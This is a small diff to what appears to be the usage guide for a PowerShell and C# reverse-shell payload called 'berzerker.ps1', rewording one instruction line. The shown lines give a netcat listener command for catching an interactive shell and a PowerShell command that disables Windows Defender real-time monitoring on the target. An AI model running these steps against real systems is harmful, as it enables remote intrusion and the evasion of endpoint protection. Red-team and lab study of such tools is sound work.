@@ -29,7 +29,7 @@
 
 For spawning an interactive shell we'll use the payload `berzerker.ps1` which is a combination of Power-shell and C#.
  
-* We'll use netcat for listening to the incoming connection and open a interactive shell. Open a terminal on your Kali machine and run `stty raw -echo; (stty size; cat) | nc -lvnp PORT`. This will start up your listener.
+* We'll use netcat for listening to the incoming connection. Open a terminal on your Kali machine and run `stty raw -echo; (stty size; cat) | nc -lvnp PORT`. This will start up your listener.
 
 * While in the initial session execute the following command to turn off windows defender `Set-MpPreference -DisableRealtimeMonitoring $true`. This will turn the windows defender off while we setup our next payload.
 
